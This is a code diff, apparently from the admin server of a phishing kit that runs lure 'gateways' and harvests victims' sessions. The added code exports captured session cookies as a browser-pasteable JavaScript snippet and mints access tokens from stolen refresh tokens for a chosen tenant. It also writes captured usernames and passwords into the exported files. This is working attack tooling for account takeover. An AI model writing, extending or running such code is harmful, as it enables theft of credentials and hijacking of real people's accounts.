     var refreshBtn = t.closest && t.closest('[data-refresh]'); if (refreshBtn) { ev.preventDefault(); return refreshCookies(refreshBtn.dataset.refresh); }
     var copyLiveBtn = t.closest && t.closest('[data-copy-live]'); if (copyLiveBtn) { ev.preventDefault(); return copyLive(copyLiveBtn.dataset.copyLive); }
     var live = t.closest && t.closest('[data-live]'); if (live) { ev.preventDefault(); return openLive(live.dataset.live); }
+    var jarJs = t.closest && t.closest('[data-jar-js]'); if (jarJs) { ev.preventDefault(); return copyJarJs(jarJs.dataset.jarJs); }
+    var tokBtn = t.closest && t.closest('[data-token]'); if (tokBtn) { ev.preventDefault(); return mintToken(tokBtn.dataset.token); }
     var sbb = t.closest && t.closest('[data-sb]'); if (sbb) { ev.preventDefault(); return openBrowser(sbb.dataset.sb); }
     var doc = t.closest && t.closest('[data-doctor]'); if (doc) { ev.preventDefault(); return healthModal(); }
     var rot = t.closest && t.closest('[data-rotate]'); if (rot) { ev.preventDefault(); return rotateModal(); }
@@ -2425,7 +2715,7 @@ const admin = http.createServer(async (req, res) => {
   if (u.pathname === '/api/gateways/new') {
     const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
     try {
-      const g = engine.createGateway({ name: b.name, host: b.host, templateId: b.templateId, html: b.html, destMode: b.destMode, destUrl: b.destUrl, ttlMs: b.ttlMs });
+      const g = engine.createGateway({ name: b.name, host: b.host, templateId: b.templateId, html: b.html, destMode: b.destMode, destUrl: b.destUrl, ttlMs: b.ttlMs, theme: b.theme, locale: b.locale, filename: b.filename });
       console.log(`${ts()} [admin] gateway ${g.host}`);
       // Provision straight away: a gateway whose host has no record is a dead
       // link, and it is not obvious that a separate Move is required.
@@ -2479,6 +2769,22 @@ const admin = http.createServer(async (req, res) => {
     const id = decodeURIComponent(u.pathname.slice('/api/template/'.length, -'/delete'.length));
     engine.deleteTemplate(id);
     return json({ ok: true });
+  }
+  if (u.pathname.startsWith('/api/session/') && u.pathname.endsWith('/jar.js')) {
+    const id = decodeURIComponent(u.pathname.slice('/api/session/'.length, -'/jar.js'.length));
+    try {
+      const out = engine.exportSession(id, 'jar.js');
+      const cookieCount = (engine.db.latestCookies(id) || { cookies: [] }).cookies.length;
+      return json({ content: out.content, filename: out.filename, cookieCount });
+    } catch (err) { return json({ error: err.message }, 400); }
+  }
+  if (u.pathname.startsWith('/api/session/') && u.pathname.endsWith('/refresh-token')) {
+    const id = decodeURIComponent(u.pathname.slice('/api/session/'.length, -'/refresh-token'.length));
+    try {
+      const r = await engine.tokenFromRefresh(id, { tenant: u.searchParams.get('tenant') || undefined });
+      console.log(`${ts()} [admin] token minted for ${id} on ${r.tenant}`);
+      return json(r);
+    } catch (err) { return json({ error: err.message }, 400); }
   }
   if (u.pathname.startsWith('/api/session/') && u.pathname.endsWith('/clear-cookies')) {
     const id = decodeURIComponent(u.pathname.slice('/api/session/'.length, -'/clear-cookies'.length));
@@ -2536,11 +2842,15 @@ const admin = http.createServer(async (req, res) => {
       const cred = credsForMany([id]).get(id) || {};
       const who = String(cred.user || '').replace(/[^A-Za-z0-9@._-]+/g, '_').slice(0, 48);
       let content = e.content;
-      if (format !== 'json' && (cred.user || cred.pass)) {
+      // `#` is a comment in Netscape-cookies and in shell, but not in JavaScript:
+      // a pasted snippet needs its first line to be real code.
+      if (format !== 'json' && format !== 'jar.js' && (cred.user || cred.pass)) {
         content = `# user: ${cred.user || '?'}\n# pass: ${cred.pass || '(none captured)'}\n` + content;
       }
       const filename = who ? e.filename.replace(/^session-/, `session-${who}-`) : e.filename;
-      const type = format === 'json' ? 'application/json' : 'text/plain; charset=utf-8';
+      const type = format === 'json' ? 'application/json'
+        : format === 'jar.js' ? 'text/javascript; charset=utf-8'
+          : 'text/plain; charset=utf-8';
       res.writeHead(200, { 'content-type': type, 'content-disposition': `attachment; filename="${filename}"`, 'cache-control': 'no-store' });
       return res.end(content);
     } catch (err) { return json({ error: err.message }, 400); }
